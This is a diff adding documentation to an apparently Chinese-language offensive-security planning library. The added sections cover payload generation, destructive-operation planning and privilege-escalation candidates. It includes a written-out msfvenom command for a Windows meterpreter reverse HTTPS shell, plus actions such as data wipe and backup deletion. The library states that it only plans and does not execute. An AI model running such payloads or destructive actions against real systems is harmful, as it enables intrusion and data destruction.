@@ -70,6 +70,43 @@ planMassTargets({ cidr: '10.0.0.0/28', ports: [80, 443], concurrency: 4,
 - `exclude` 支持单 IP 与 CIDR；
 - 批次按 `concurrency`（1–64）切分。
 
+## 载荷工厂
+
+```js
+planPayload({ os: 'windows', arch: 'x64', lhost: '10.0.0.1', lport: 8443 })
+// msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.0.1 LPORT=8443 -f exe -o [OUTPUT]
+
+formatShellcode([0x41, 0x42], { format: 'c' })   // "\x41\x42"
+```
+
+- 10 种载荷（windows/linux/php/java/python），`kind`: reverse / web / stager；
+- `encoder` 取 4 种之一，`iterations` 0–30（非零时自动 `-i`）；
+- 只生成命令，不执行 `msfvenom`。
+
+## 破坏性操作
+
+```js
+planDestructive({ actions: ['data-wipe', 'service-stop'], target: 'host-01' })
+// dryRun 默认 true → status: 'planned'
+planDestructive({ dryRun: false, confirm: true, actions: ['service-stop'] })
+// status: 'approved-not-executed'（仍不执行）
+assessImpact({ actions: ['data-wipe', 'backup-delete'] })   // level: critical
+```
+
+5 类操作：`data-wipe` / `backup-delete` / `service-stop` / `account-disable` / `config-corrupt`，
+各自带 `impact`、`reversible`、`requires` 与不可逆提示。
+
+## 提权路径
+
+```js
+planPrivesc({ platform: 'linux', facts: { suid: true, kernelVersion: '5.4.0-1' } })
+// candidates（按 risk 排序）+ unverified（未提供事实的路径）
+```
+
+Linux：SUID / sudo NOPASSWD / capabilities / 可写 cron / 可写 systemd unit / 内核版本；
+Windows：Token 权限 / 服务权限 / UAC 级别。每条带 `check`（操作者自行执行的命令）与 `exploitHint`。
+`observed` 只是调用方断言，不代表已复核。
+
 ## 边界
 
 - 只读规划与编排：没有任何网络调用；
